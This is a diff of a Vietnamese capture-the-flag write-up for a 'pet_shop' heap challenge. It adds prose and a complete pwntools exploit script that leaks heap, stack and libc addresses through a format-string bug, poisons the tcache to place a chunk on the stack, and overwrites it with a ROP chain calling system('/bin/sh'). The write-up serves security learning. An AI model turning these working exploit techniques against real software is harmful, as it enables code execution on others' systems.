@@ -804,7 +804,7 @@ p.sendlineafter(b'>',b'a')
 
 <img width="883" height="530" alt="image" src="https://github.com/user-attachments/assets/c48567b7-69d5-4523-92d1-146974137ee6" />
 
-Khi đã đẩy được fake chunk vào bins thì malloc chunk đầu để đẩy fake chunk lên đầu. Malloc lần nữa để lấy fake chunk.
+Khi đã đẩy được fake chunk vào bins thì malloc lần 1 để đẩy fake chunk lên đầu. Malloc lần nữa để lấy fake chunk.
 
 ```py
 p.sendlineafter(b'>',b'1')  #malloc chunk đầu
@@ -816,9 +816,109 @@ p.sendlineafter(b'>',b'1')
 p.sendlineafter(b'>',b'0')
 ```
 
+<img width="916" height="188" alt="image" src="https://github.com/user-attachments/assets/844b4044-5674-4a9f-a6c1-d9d444b29b94" />
+
+Vùng stack đã vào `pet_inventory`. Gọi `edit_pet` để ghi đè ROPchain system['/bin/sh'] nữa để chuyển hướng chương trình tạo shell.
+
+Cuối cùng nhập lựa chọn để break và thực thi.
+
+```py
+ret=libc.address+0x0000000000028a92
+pop_rdi=libc.address+0x000000000010c08d
+
+payload=b'a'*14
+payload+=p64(ret)
+payload+=p64(pop_rdi) + p64(next(libc.search(b'/bin/sh')))
+payload+=p64(libc.sym['system'])
+
+p.sendlineafter(b'>',b'3')
+p.sendlineafter(b'>',b'0')
+p.sendlineafter(b'>',b'a')
+p.sendlineafter(b'>',payload)
+
+p.sendlineafter(b'>',b'4')  #thoát vòng lặp
+```
 
 # RESULT
 
 <img width="1323" height="583" alt="image" src="https://github.com/user-attachments/assets/5f850930-e258-4d8d-a1a4-36ac1aad35d1" />
 
+# Full Script
 
+```py
+#!/usr/bin/env python3
+
+from pwn import *
+
+exe = ELF("./pet_shop_patched")
+libc = ELF("./libc.so.6")
+ld = ELF("./ld-2.39.so")
+
+context.binary = exe
+
+p=process(exe.path)
+
+# HEAP LEAK
+p.sendlineafter(b'>',b'1')
+p.sendlineafter(b'>',b'1')
+p.sendlineafter(b'>',b'0')
+
+p.sendlineafter(b'>',b'2')
+p.sendlineafter(b'>',b'0')
+
+p.sendlineafter(b'>',b'3')
+p.sendlineafter(b'>',b'0')
+p.recvuntil(b'name: ')
+heap_leak=u64(p.recv(5)+b'\x00'*3)
+heap_leak=heap_leak<<12
+log.info('heap leak: '+hex(heap_leak))
+
+# STACK-LIBC LEAK
+p.sendlineafter(b'>',b'%8$p%13$p')
+p.sendlineafter(b'>',b'A')
+p.recvuntil(b'to:')
+data=p.recvline().split(b'0x')
+
+stack_leak=int(data[1],16)
+log.info('stack leak: '+hex(stack_leak))
+
+libc_leak=int(data[2],16)
+libc.address=libc_leak-0x2a1ca
+log.info('libc leak: '+hex(libc_leak))
+
+# TCACHE POISON
+p.sendlineafter(b'>',b'2')
+p.sendlineafter(b'>',b'0')
+
+pos=heap_leak+0x2f0
+target=stack_leak-0x10
+fake_chunk=target^(pos>>12)
+
+p.sendlineafter(b'>',b'3')
+p.sendlineafter(b'>',b'0')
+p.sendlineafter(b'>',p64(fake_chunk))
+p.sendlineafter(b'>',b'a')
+
+p.sendlineafter(b'>',b'1')
+p.sendlineafter(b'>',b'1')
+p.sendlineafter(b'>',b'0')
+
+p.sendlineafter(b'>',b'1')
+p.sendlineafter(b'>',b'1')
+p.sendlineafter(b'>',b'0')
+
+ret=libc.address+0x0000000000028a92
+pop_rdi=libc.address+0x000000000010c08d
+payload=b'a'*14
+payload+=p64(ret)
+payload+=p64(pop_rdi) + p64(next(libc.search(b'/bin/sh')))
+payload+=p64(libc.sym['system'])
+p.sendlineafter(b'>',b'3')
+p.sendlineafter(b'>',b'0')
+p.sendlineafter(b'>',b'a')
+p.sendlineafter(b'>',payload)
+
+p.sendlineafter(b'>',b'4')
+
+p.interactive()
+```
